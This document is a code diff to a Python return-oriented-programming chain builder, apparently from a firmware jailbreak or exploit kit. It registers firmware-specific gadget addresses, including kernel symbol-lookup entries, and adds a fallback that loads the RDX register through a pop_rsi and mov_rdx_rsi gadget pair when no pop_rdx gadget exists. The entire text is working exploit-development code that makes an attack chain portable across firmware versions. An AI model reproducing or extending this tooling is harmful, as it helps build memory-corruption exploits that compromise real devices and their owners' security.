@@ -13,6 +13,7 @@ def set_firmware(fw):
     global LC_POP_RDI, LC_POP_RSI, LC_POP_RDX, LC_POP_RAX, LC_POP_RCX
     global LC_PIVOT, LC_STORE, LC_RET, LC_LOAD_RDI, LC_POP_RBX_R14
     global LC_ADD_RAX_RDI, LC_CALL_RAX, LC_JMP_RAX, LC_MOV_R8_RBX_CALL_RAX
+    global LC_MOV_RDX_RSI
     global LK, LK_SYSCTLBYNAME, LK_POP_RBX_R14, LK_KERNEL_DLSYM
     global N_SENDNOTIF, N_PLT_USLEEP, N_PLT_IOCTL, N_PLT_SOCKETEX
     global N_PLT_BIND, N_PLT_LISTEN, N_PLT_ACCEPT, N_PLT_READ, N_PLT_MEMCPY
@@ -29,7 +30,7 @@ def set_firmware(fw):
 
     LC_POP_RDI   = _lc['pop_rdi']
     LC_POP_RSI   = _lc['pop_rsi']
-    LC_POP_RDX   = _lc['pop_rdx']
+    LC_POP_RDX   = _lc.get('pop_rdx')
     LC_POP_RAX   = _lc['pop_rax']
     LC_POP_RCX   = _lc['pop_rcx']
     LC_PIVOT     = _lc['pivot']
@@ -39,6 +40,7 @@ def set_firmware(fw):
     LC_POP_RBX_R14 = _lc['pop_rbx_r14']
     LC_ADD_RAX_RDI = _lc.get('add_rax_rdi')
     LC_MOV_R8_RBX_CALL_RAX = _lc.get('mov_r8_rbx_call_rax')
+    LC_MOV_RDX_RSI = _lc.get('mov_rdx_rsi')
     LC_CALL_RAX    = _lc['call_rax']
     LC_JMP_RAX     = _lc['jmp_rax']
 
@@ -185,7 +187,14 @@ class Rop:
     def nop(self): self.qw(self._lc(LC_RET))
     def pop_rdi(self, v): self.qw(self._lc(LC_POP_RDI)); self.qw(v)
     def pop_rsi(self, v): self.qw(self._lc(LC_POP_RSI)); self.qw(v)
-    def pop_rdx(self, v): self.qw(self._lc(LC_POP_RDX)); self.qw(v)
+    def pop_rdx(self, v):
+        if LC_POP_RDX is not None:
+            self.qw(self._lc(LC_POP_RDX)); self.qw(v)
+        elif LC_MOV_RDX_RSI is not None:
+            self.qw(self._lc(LC_POP_RSI)); self.qw(v)
+            self.qw(self._lc(LC_MOV_RDX_RSI))
+        else:
+            raise RuntimeError('No RDX-loading gadget for this firmware')
     def pop_rcx(self, v): self.qw(self._lc(LC_POP_RCX)); self.qw(v)
     def pop_rax(self, v): self.qw(self._lc(LC_POP_RAX)); self.qw(v)
     def store(self): self.qw(self._lc(LC_STORE))
